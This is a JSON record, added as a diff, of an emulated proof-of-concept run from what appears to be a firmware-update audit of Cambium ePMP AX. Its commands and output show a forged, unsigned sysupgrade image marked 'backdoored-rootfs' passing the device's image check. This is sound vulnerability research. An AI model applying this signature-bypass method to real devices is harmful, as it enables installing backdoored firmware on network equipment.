@@ -1,0 +1,187 @@
+{
+ "poc": "B11-08 emu_fullsystem",
+ "date": "2026-12-28 18:46:39",
+ "rootfs": "/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Cambium/ePMP_AX__B11-08/_work/emu/rootfs",
+ "inputs": {
+  "forged_recovery.img": {
+   "size": 10804,
+   "sha256": "9300c8c307eab8b33e438fc22c231116d85a7ebbb798776069d2fedaef270c18"
+  },
+  "forged_sysupgrade.img": {
+   "size": 1476,
+   "sha256": "8bde989944db7f13ccc575da5d6ff41592e054b0b082364a846afaf5b1b77b6b"
+  },
+  "ePMP-AX-v5.6.0.img": {
+   "size": 48424520,
+   "sha256": "febba4bea3824b3ac93fb946229259fe8a7d3e3cfbf421fad435f94e7a6bb27e"
+  }
+ },
+ "steps": [
+  {
+   "kind": "boot",
+   "boot_outcome": "ReachOK",
+   "ok": true,
+   "host_port": 37411,
+   "port_forwards": {
+    "80": 37411,
+    "443": 39221,
+    "8080": 41375
+   },
+   "readiness": {
+    "ready": true,
+    "tcp_listening": true,
+    "http_status": 200,
+    "body_bytes": 9178,
+    "hollow": false,
+    "reason": "web server answered with a non-hollow HTTP response"
+   },
+   "boot_s": 25.981,
+   "t": 26.0
+  },
+  {
+   "kind": "http",
+   "name": "GET / (live vendor web server)",
+   "status": "HTTP/1.1 200 OK",
+   "server": [
+    "Server: Cambium HTTP Server"
+   ],
+   "body_bytes": 9909,
+   "title": "<title>ePMP",
+   "t": 26.0
+  },
+  {
+   "kind": "guest",
+   "name": "guest_facts",
+   "cmd": "uname -m; grep -e DISTRIB_RELEASE -e DISTRIB_DESCRIPTION /etc/openwrt_release",
+   "rc": 0,
+   "out": "armv7l\nDISTRIB_RELEASE='Chaos Calmer'\nDISTRIB_DESCRIPTION='OpenWrt Chaos Calmer 15.05.1'",
+   "t": 26.05
+  },
+  {
+   "kind": "guest",
+   "name": "guest_memory_and_tools",
+   "cmd": "grep -e MemTotal -e MemAvailable /proc/meminfo; ls -l /usr/sbin/sw-upgrader /sbin/sysupgrade",
+   "rc": 0,
+   "out": "grep -e MemTotal -e MemAvailable /proc/meminfo; ls -l /usr/sbin/# grep -e MemTotal -e MemAvailable /proc/meminfo; ls -l /usr/sbin/sw-upgrader /s\nbin/sysupgrade\nMemTotal:         500660 kB\nMemAvailable:     389468 kB\n-rwxr-xr-x    1 root     root          6187 Jan  1  1970 /sbin/sysupgrade\n-rwxr-xr-x    1 root     root         62156 Jan  1  1970 /usr/sbin/sw-upgrader",
+   "t": 26.11
+  },
+  {
+   "kind": "guest",
+   "name": "reboot_stand_in",
+   "cmd": "mkdir -p /tmp/fb; echo '#!/bin/sh' > /tmp/fb/reboot; echo 'echo [stand-in] $0 $*' >> /tmp/fb/reboot; chmod 755 /tmp/fb/reboot",
+   "rc": 0,
+   "out": "mkdir -p /tmp/fb; echo '#!/bin/sh' > /tmp/fb/reboot; echo 'echo # mkdir -p /tmp/fb; echo '#!/bin/sh' > /tmp/fb/reboot; echo 'echo [stand-in] $0 \n$*' >> /tmp/fb/reboot; chmod 755 /tmp/fb/reboot",
+   "t": 26.16
+  },
+  {
+   "kind": "guest",
+   "name": "mtd_stand_in",
+   "cmd": "cp /tmp/fb/reboot /tmp/fb/mtd; ls -l /tmp/fb",
+   "rc": 0,
+   "out": "cp /tmp/fb/reboot /tmp/fb/mtd; ls -l /tmp/fb\necho __RC_4152082_2# cp /tmp/fb/reboot /tmp/fb/mtd; ls -l /tmp/fb\n7__=$?\n-rwxr-xr-x    1 root     root            32 Dec 28 10:47 mtd\n-rwxr-xr-x    1 root     root            32 Dec 28 10:47 reboot",
+   "t": 26.2
+  },
+  {
+   "kind": "guest",
+   "name": "get_forged_recovery",
+   "cmd": "cd /tmp; curl -s -m 60 -o forged_recovery.img http://192.168.0.2:42157/forged_recovery.img; ls -l forged_recovery.img",
+   "rc": 0,
+   "out": "cd /tmp; curl -s -m 60 -o forged_recovery.img http://192.168.0.2# cd /tmp; curl -s -m 60 -o forged_recovery.img http://192.168.0.2:42157/forged_\nrecovery.img; ls -l forged_recovery.img\n4152082_28__=$?\n-rw-r--r--    1 root     root         10804 Dec 28 10:47 forged_recovery.img",
+   "t": 26.4
+  },
+  {
+   "kind": "guest",
+   "name": "get_forged_sysupgrade",
+   "cmd": "cd /tmp; curl -s -m 60 -o forged_sysupgrade.img http://192.168.0.2:42157/forged_sysupgrade.img; ls -l forged_sysupgrade.img",
+   "rc": 0,
+   "out": "cd /tmp; curl -s -m 60 -o forged_sysupgrade.img http://192.168.0# cd /tmp; curl -s -m 60 -o forged_sysupgrade.img http://192.168.0.2:42157/forge\nd_sysupgrade.img; ls -l forged_sysupgrade.img\n-rw-r--r--    1 root     root          1476 Dec 28 10:47 forged_sysupgrade.img",
+   "t": 26.51
+  },
+  {
+   "kind": "guest",
+   "name": "sha256_in_guest",
+   "cmd": "sha256sum /tmp/forged_recovery.img /tmp/forged_sysupgrade.img",
+   "rc": 0,
+   "out": "# sha256sum /tmp/forged_recovery.img /tmp/forged_sysupgrade.img\n9300c8c307eab8b33e438fc22c231116d85a7ebbb798776069d2fedaef270c18  /tmp/forged_recovery.img\n8bde989944db7f13ccc575da5d6ff41592e054b0b082364a846afaf5b1b77b6b  /tmp/forged_sysupgrade.img",
+   "t": 26.55
+  },
+  {
+   "kind": "guest",
+   "name": "sw_upgrader_usage",
+   "cmd": "/usr/sbin/sw-upgrader -h 2>&1 | head -6",
+   "rc": 0,
+   "out": "/usr/sbin/sw-upgrader -h 2>&1 | head -6\n?\nsw-upgrader V1.2: Usage: sw-upgrader [options] <URI or path>\nOptions:\n\t-t\ttest firmware image, but don't flash it\n\t-T\ttries of download image; value > 0; default: 2\n\t-h\tthis message\n\t-c\tinitiate clean procedure",
+   "t": 26.59
+  },
+  {
+   "kind": "guest",
+   "name": "sw_upgrader_test_forged",
+   "cmd": "PATH=/tmp/fb:$PATH /usr/sbin/sw-upgrader -t /tmp/forged_recovery.img; echo \"rc=$?\"",
+   "rc": 0,
+   "out": "PATH=/tmp/fb:$PATH /usr/sbin/sw-upgrader -t /tmp/forged_recovery# PATH=/tmp/fb:$PATH /usr/sbin/sw-upgrader -t /tmp/forged_recovery.img; echo \"rc\n=$?\"\nsw-upgrader[192]: ###!! File for upgrade: /tmp/forged_recovery.img \nsw-upgrader[192]: ###!! PCreate new PID file \nsw-upgrader[192]: ###!! PID was got: 192 \nsw-upgrader[192]: ###!! Upgrade started \n[   10.967955] sw-upgrader (192): drop_caches: 3\nsw-upgrader[192]: Link verified, link type: 0, process state: 0, error state: 0 \nsw-upgrader[192]: ###!! do_sw_update_from_link started, link: /tmp/forged_recovery.img\nsw-upgrader[192]: ###!! Image was loaded, error state: 8\nFile type doesn't determined, error \nsw-upgrader[192]: SW_UPD: main: sw-upgrader - success!\nrc=1",
+   "t": 31.7
+  },
+  {
+   "kind": "guest",
+   "name": "sysupgrade_path_has_no_signature_code",
+   "cmd": "grep -c -e signature -e dgst -e sw-upgrader -e openssl /lib/upgrade/platform.sh /sbin/sysupgrade /lib/upgrade/common.sh",
+   "rc": 1,
+   "out": "grep -c -e signature -e dgst -e sw-upgrader -e openssl /lib/upgr# grep -c -e signature -e dgst -e sw-upgrader -e openssl /lib/upgrade/platform.s\nh /sbin/sysupgrade /lib/upgrade/common.sh\nC_4152082_33__=$?\n/lib/upgrade/platform.sh:0\n/sbin/sysupgrade:0\n/lib/upgrade/common.sh:0",
+   "t": 31.79
+  },
+  {
+   "kind": "guest",
+   "name": "sysupgrade_test_forged_ubi",
+   "cmd": "PATH=/tmp/fb:$PATH /sbin/sysupgrade --test /tmp/forged_sysupgrade.img; echo \"rc=$?\"",
+   "rc": 0,
+   "out": "PATH=/tmp/fb:$PATH /sbin/sysupgrade --test /tmp/forged_sysupgrad# PATH=/tmp/fb:$PATH /sbin/sysupgrade --test /tmp/forged_sysupgrade.img; echo \"r\nc=$?\"\nfind: /proc/device-tree/soc/: No such file or directory\nWarning: optional section \"sbl1\" missing from \"/tmp/forged_sysupgrade.img\". Continue...\nWarning: optional section \"sbl2\" missing from \"/tmp/forged_sysupgrade.img\". Continue...\nWarning: optional section \"u-boot\" missing from \"/tmp/forged_sysupgrade.img\". Continue...\nWarning: optional section \"lkboot\" missing from \"/tmp/forged_sysupgrade.img\". Continue...\nWarning: optional section \"ddr-unknown\" missing from \"/tmp/forged_sysupgrade.img\". Continue...\nWarning: optional section \"ssd\" missing from \"/tmp/forged_sysupgrade.img\". Continue...\nWarning: optional section \"tz\" missing from \"/tmp/forged_sysupgrade.img\". Continue...\nWarning: optional section \"rpm\" missing from \"/tmp/forged_sysupgrade.img\". Continue...\n[   16.813878] sh (210): drop_caches: 3\nstat: No such file or directory\n/sys/devices/system/qfprom/qfprom0/authenticate: No such file or directory\nrc=0",
+   "t": 32.69
+  },
+  {
+   "kind": "guest",
+   "name": "sysupgrade_test_no_mandatory_section",
+   "cmd": "PATH=/tmp/fb:$PATH /sbin/sysupgrade --test /tmp/forged_recovery.img; echo \"rc=$?\"",
+   "rc": 0,
+   "out": "PATH=/tmp/fb:$PATH /sbin/sysupgrade --test /tmp/forged_recovery.# PATH=/tmp/fb:$PATH /sbin/sysupgrade --test /tmp/forged_recovery.img; echo \"rc=\n$?\"\nfind: /proc/device-tree/soc/: No such file or directory\nError: mandatory section(s) missing from \"/tmp/forged_recovery.img\". Abort...\nImage check 'platform_check_image' failed.\nrc=1",
+   "t": 33.04
+  },
+  {
+   "kind": "guest",
+   "name": "dumpimage_debug",
+   "cmd": "dumpimage -l /tmp/forged_sysupgrade.img 2>&1 | head -8; dumpimage -i /tmp/forged_sysupgrade.img -o /tmp/x.bin -T flat_dt -p 0 ubi-evil; echo \"rc=$?\"; ls -l /tmp/x.bin",
+   "rc": 0,
+   "out": "dumpimage -l /tmp/forged_sysupgrade.img 2>&1 | head -8; dumpimag# dumpimage -l /tmp/forged_sysupgrade.img 2>&1 | head -8; dumpimage -i /tmp/forg\ned_sysupgrade.img -o /tmp/x.bin -T flat_dt -p 0 ubi-evil; echo \"rc=$?\"; ls -l /t\nmp/x.bin\n\nFIT description: PoC image for the sysupgrade path (unsigned)\nCreated:         Mon Jan 29 11:59:39 2024\n Image 0 (ubi-evil)\n  Description:  backdoored-rootfs (PoC marker)\n  Created:      Mon Jan 29 11:59:39 2024\n  Type:         Firmware\n  Compression:  uncompressed\n  Data Size:    1040 Bytes = 1.02 kB = 0.00 MB\nExtracted:\n Image 0 (ubi-evil)\n  Description:  backdoored-rootfs (PoC marker)\n  Created:      Mon Jan 29 11:59:39 2024\n  Type:         Firmware\n  Compression:  uncompressed\n  Data Size:    1040 Bytes = 1.02 kB = 0.00 MB\n  Architecture: ARM\n  Load Address: unavailable\n  Hash algo:    crc32\n  Hash value:   30d027c4\nrc=0\n-rw-------    1 root     root          1040 Dec 28 10:47 /tmp/x.bin",
+   "t": 33.14
+  },
+  {
+   "kind": "guest",
+   "name": "platform_check_image_direct",
+   "cmd": "PATH=/tmp/fb:$PATH sh -c '. /lib/upgrade/platform.sh; platform_check_image /tmp/forged_sysupgrade.img; echo rc=$?'",
+   "rc": 0,
+   "out": "# PATH=/tmp/fb:$PATH sh -c '. /lib/upgrade/platform.sh; platform_check_image /tm\np/forged_sysupgrade.img; echo rc=$?'\n2082_37__=$?\nfind: /proc/device-tree/soc/: No such file or directory\nWarning: optional section \"sbl1\" missing from \"/tmp/forged_sysupgrade.img\". Continue...\nWarning: optional section \"sbl2\" missing from \"/tmp/forged_sysupgrade.img\". Continue...\nWarning: optional section \"u-boot\" missing from \"/tmp/forged_sysupgrade.img\". Continue...\nWarning: optional section \"lkboot\" missing from \"/tmp/forged_sysupgrade.img\". Continue...\nWarning: optional section \"ddr-unknown\" missing from \"/tmp/forged_sysupgrade.img\". Continue...\nWarning: optional section \"ssd\" missing from \"/tmp/forged_sysupgrade.img\". Continue...\nWarning: optional section \"tz\" missing from \"/tmp/forged_sysupgrade.img\". Continue...\nWarning: optional section \"rpm\" missing from \"/tmp/forged_sysupgrade.img\". Continue...\n[   18.065491] sh (284): drop_caches: 3\nstat: No such file or directory\n/sys/devices/system/qfprom/qfprom0/authenticate: No such file or directory\nrc=0",
+   "t": 33.92
+  }
+ ],
+ "boot": {
+  "boot_outcome": "ReachOK",
+  "ok": true,
+  "host_port": 37411,
+  "port_forwards": {
+   "80": 37411,
+   "443": 39221,
+   "8080": 41375
+  },
+  "readiness": {
+   "ready": true,
+   "tcp_listening": true,
+   "http_status": 200,
+   "body_bytes": 9178,
+   "hollow": false,
+   "reason": "web server answered with a non-hollow HTTP response"
+  },
+  "boot_s": 25.981
+ },
+ "kernel": "/home/tangzhizhuo/datasets/kernels/arm_virt/vmlinuz-6.1.0-50-armmp",
+ "qemu_command": "/usr/bin/qemu-system-arm -M virt,highmem=off -cpu cortex-a15 -m 512 -nographic -kernel /home/tangzhizhuo/datasets/kernels/arm_virt/vmlinuz-6.1.0-50-armmp -initrd /tmp/mvp_microvm_mf7ram5w/boot_profile.cpio.gz -append console=ttyAMA0 rdinit=/init -netdev user,id=n0,net=192.168.0.0/24,host=192.168.0.2,hostfwd=tcp:127.0.0.1:37411-192.168.0.1:80,hostfwd=tcp:127.0.0.1:39221-192.168.0.1:443,hostfwd=tcp:127.0.0.1:41375-192.168.0.1:8080 -device virtio-net-device,netdev=n0 -drive file=/tmp/mvp_microvm_mf7ram5w/vmstate.qcow2,format=qcow2,if=none,id=hd0 -device virtio-blk-device,drive=hd0 -serial unix:/tmp/mvp_microvm_mf7ram5w/ttyS0.sock,server,nowait -qmp unix:/tmp/mvp_microvm_mf7ram5w/qmp.sock,server,nowait -monitor none -no-reboot -pidfile /tmp/mvp_microvm_mf7ram5w/qemu.pid",
+ "closed": true
+}
